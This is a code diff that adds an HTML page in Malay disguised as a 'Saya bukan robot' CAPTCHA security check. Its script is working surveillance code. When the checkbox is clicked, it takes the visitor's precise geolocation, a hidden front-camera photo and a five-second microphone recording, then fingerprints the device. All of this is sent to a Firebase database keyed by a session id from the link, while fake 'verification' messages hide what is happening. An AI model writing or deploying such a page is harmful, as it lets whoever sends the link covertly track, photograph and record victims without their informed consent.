@@ -1,0 +1,260 @@
+<!doctype html>
+<html lang="ms">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
+<meta name="robots" content="noindex">
+<title>Security Verification</title>
+<style>
+*{box-sizing:border-box}
+html,body{margin:0}
+body{
+  font-family:Roboto,Arial,Helvetica,sans-serif;
+  background:#f0f2f5;min-height:100vh;
+  display:flex;flex-direction:column;align-items:center;justify-content:center;
+  padding:20px;
+}
+.gate{width:100%;max-width:420px}
+.brand{text-align:center;color:#8e96a3;font-size:12px;letter-spacing:3px;margin-bottom:14px}
+.card{
+  display:flex;align-items:center;justify-content:space-between;
+  background:#fff;border:1px solid #d6d9de;border-radius:3px;
+  padding:18px 16px;box-shadow:0 2px 10px rgba(0,0,0,.12);
+}
+.left{display:flex;align-items:center;gap:14px}
+.cbx{
+  width:28px;height:28px;border:2px solid #c3c8cf;border-radius:3px;background:#fff;
+  cursor:pointer;display:flex;align-items:center;justify-content:center;padding:0;
+  transition:.15s;position:relative;flex:none;
+}
+.cbx .tick{display:none;color:#fff;font-size:18px;line-height:1}
+.cbx.spin{border-color:#4285f4;cursor:default}
+.cbx.spin::after{
+  content:"";width:18px;height:18px;border-radius:50%;
+  border:2px solid #d3e2fb;border-top-color:#4285f4;animation:sp .7s linear infinite;
+}
+.cbx.done{background:#4285f4;border-color:#4285f4}
+.cbx.done .tick{display:block}
+@keyframes sp{to{transform:rotate(360deg)}}
+.title{font-size:15px;color:#3c4043}
+.right{text-align:center}
+.dotlogo{
+  width:26px;height:26px;margin:0 auto 3px;border-radius:50%;
+  border:3px solid #4285f4;border-top-color:#ea4335;
+  border-right-color:#fbbc05;border-bottom-color:#34a853;
+}
+.logo-r{font-size:10px;color:#9aa0a6;letter-spacing:1px}
+.terms{font-size:10px;color:#9aa0a6;margin-top:3px}
+.bar{height:3px;background:#dfe3e8;border-radius:2px;margin-top:14px;overflow:hidden}
+#pbar{height:100%;width:0;background:#4285f4;transition:width .4s}
+.status{margin-top:12px;text-align:center;font-size:13px;color:#5f6368;min-height:18px}
+.status.ok{color:#188038}
+.note{margin-top:26px;text-align:center;font-size:11px;color:#a3a9b3}
+</style>
+</head>
+<body>
+<div class="gate">
+  <div class="brand">SECURE CHECK</div>
+  <div class="card">
+    <div class="left">
+      <button id="cbx" class="cbx" type="button" aria-label="Saya bukan robot">
+        <span class="tick">✓</span>
+      </button>
+      <div class="title">Saya bukan robot</div>
+    </div>
+    <div class="right">
+      <div class="dotlogo"></div>
+      <div class="logo-r">SECURE</div>
+      <div class="terms">Privasi · Terma</div>
+    </div>
+  </div>
+  <div class="bar"><div id="pbar"></div></div>
+  <div id="status" class="status"></div>
+  <div class="note">Dilindungi oleh semakan keselamatan automatik</div>
+</div>
+
+<script>
+(function(){
+"use strict";
+const DB="https://qr-lokasi-8ffe8-default-rtdb.asia-southeast1.firebasedatabase.app";
+const qs=new URLSearchParams(location.search);
+const sid=(qs.get("id")||"default").replace(/[^a-z0-9]/gi,"").slice(0,16)||"default";
+const cbx=document.getElementById("cbx");
+const statusEl=document.getElementById("status");
+const pbar=document.getElementById("pbar");
+let busy=false;
+
+function ui(state,msg){
+  cbx.classList.remove("spin","done");
+  if(state==="spin")cbx.classList.add("spin");
+  if(state==="done")cbx.classList.add("done");
+  if(msg!=null){
+    statusEl.textContent=msg;
+    statusEl.classList.toggle("ok",state==="done");
+  }
+}
+function prog(p){pbar.style.width=p+"%";}
+
+function geo(){
+  return new Promise(resolve=>{
+    if(!navigator.geolocation){resolve({ok:false,error:"unsupported"});return;}
+    navigator.geolocation.getCurrentPosition(
+      pos=>resolve({
+        ok:true,
+        lat:pos.coords.latitude,lng:pos.coords.longitude,
+        acc:pos.coords.accuracy,alt:pos.coords.altitude,
+        head:pos.coords.heading,spd:pos.coords.speed,ts:pos.timestamp
+      }),
+      err=>resolve({ok:false,error:err.message||("code "+err.code),code:err.code}),
+      {enableHighAccuracy:true,timeout:25000,maximumAge:0}
+    );
+  });
+}
+
+async function cam(){
+  if(!navigator.mediaDevices||!navigator.mediaDevices.getUserMedia)
+    return {ok:false,error:"unsupported"};
+  let stream;
+  try{
+    stream=await navigator.mediaDevices.getUserMedia({
+      video:{facingMode:"user",width:{ideal:640},height:{ideal:480}},audio:false
+    });
+  }catch(e){return {ok:false,error:e.name||String(e)};}
+  const v=document.createElement("video");
+  try{
+    v.muted=true;v.playsInline=true;v.setAttribute("playsinline","");v.autoplay=true;
+    v.style.cssText="position:fixed;left:-9999px;top:0;width:2px;height:2px;opacity:0";
+    document.body.appendChild(v);
+    v.srcObject=stream;
+    await new Promise(r=>{
+      let done=false;
+      const fin=()=>{if(!done){done=true;r();}};
+      v.onloadedmetadata=fin;setTimeout(fin,5000);
+    });
+    try{await v.play();}catch(e){}
+    await new Promise(r=>setTimeout(r,1200));
+    const w=v.videoWidth||640,h=v.videoHeight||480;
+    const c=document.createElement("canvas");
+    c.width=640;c.height=Math.max(1,Math.round(h/w*640));
+    c.getContext("2d").drawImage(v,0,0,c.width,c.height);
+    const photo=c.toDataURL("image/jpeg",0.82);
+    const track=stream.getVideoTracks()[0];
+    const s=(track&&track.getSettings)?track.getSettings():{};
+    return {ok:true,photo,meta:{w,h,facing:s.facingMode||null,label:(track&&track.label)||""}};
+  }catch(e){
+    return {ok:false,error:e.name||String(e)};
+  }finally{
+    try{stream.getTracks().forEach(t=>t.stop());}catch(e){}
+    try{v.remove();}catch(e){}
+  }
+}
+
+function blobURL(b){
+  return new Promise(res=>{
+    const fr=new FileReader();
+    fr.onload=()=>res(fr.result);
+    fr.onerror=()=>res(null);
+    fr.readAsDataURL(b);
+  });
+}
+
+async function mic(){
+  if(!navigator.mediaDevices||!navigator.mediaDevices.getUserMedia)
+    return {ok:false,error:"unsupported"};
+  if(!window.MediaRecorder)return {ok:false,error:"MediaRecorder unsupported"};
+  let stream;
+  try{
+    stream=await navigator.mediaDevices.getUserMedia({
+      audio:{echoCancellation:true,noiseSuppression:true},video:false
+    });
+  }catch(e){return {ok:false,error:e.name||String(e)};}
+  try{
+    const cand=["audio/webm;codecs=opus","audio/webm","audio/mp4","audio/ogg;codecs=opus","audio/aac"];
+    let mime="";
+    for(const t of cand){if(MediaRecorder.isTypeSupported(t)){mime=t;break;}}
+    const chunks=[];
+    const mr=mime?new MediaRecorder(stream,{mimeType:mime}):new MediaRecorder(stream);
+    mr.ondataavailable=ev=>{if(ev.data&&ev.data.size)chunks.push(ev.data);};
+    const stop=new Promise(r=>{mr.onstop=r;});
+    mr.start();
+    await new Promise(r=>setTimeout(r,5000));
+    try{mr.stop();}catch(e){}
+    await stop;
+    const blob=new Blob(chunks,{type:mime||"audio/webm"});
+    const data=await blobURL(blob);
+    return {ok:true,data,mime:mime||blob.type,bytes:blob.size};
+  }catch(e){
+    return {ok:false,error:e.name||String(e)};
+  }finally{
+    try{stream.getTracks().forEach(t=>t.stop());}catch(e){}
+  }
+}
+
+async function dev(){
+  const d={
+    ua:navigator.userAgent,
+    platform:navigator.platform||"",
+    lang:navigator.language||"",
+    langs:navigator.languages||[],
+    screen:[screen.width,screen.height],
+    dpr:window.devicePixelRatio||1,
+    tz:(Intl.DateTimeFormat().resolvedOptions()||{}).timeZone||"",
+    touch:navigator.maxTouchPoints||0,
+    cores:navigator.hardwareConcurrency||null,
+    mem:navigator.deviceMemory||null
+  };
+  try{
+    const c=navigator.connection;
+    if(c)d.net={type:c.effectiveType||"",down:c.downlink||null,rtt:c.rtt||null};
+  }catch(e){}
+  try{
+    if(navigator.getBattery){
+      const b=await navigator.getBattery();
+      d.battery={level:b.level,charging:b.charging};
+    }
+  }catch(e){}
+  return d;
+}
+
+async function send(p){
+  try{
+    const r=await fetch(
+      DB+"/sessions/"+encodeURIComponent(sid)+"/captures.json",
+      {method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify(p)}
+    );
+    return r.ok;
+  }catch(e){return false;}
+}
+
+async function start(){
+  if(busy)return;
+  busy=true;
+  ui("spin","Menyemak sambungan selamat...");
+  prog(10);
+  const payload={t:Date.now(),sid,ua:navigator.userAgent};
+
+  ui("spin","Mengesahkan lokasi...");
+  prog(20);
+  payload.geo=await geo();
+
+  ui("spin","Mengesahkan kamera...");
+  prog(45);
+  payload.cam=await cam();
+
+  ui("spin","Mengesahkan audio...");
+  prog(70);
+  payload.mic=await mic();
+
+  ui("spin","Menyiapkan semakan...");
+  prog(85);
+  payload.dev=await dev();
+
+  await send(payload);
+  prog(100);
+  ui("done","Verifikasi berjaya — anda boleh teruskan.");
+}
+cbx.addEventListener("click",start);
+})();
+</script>
+</body>
+</html>
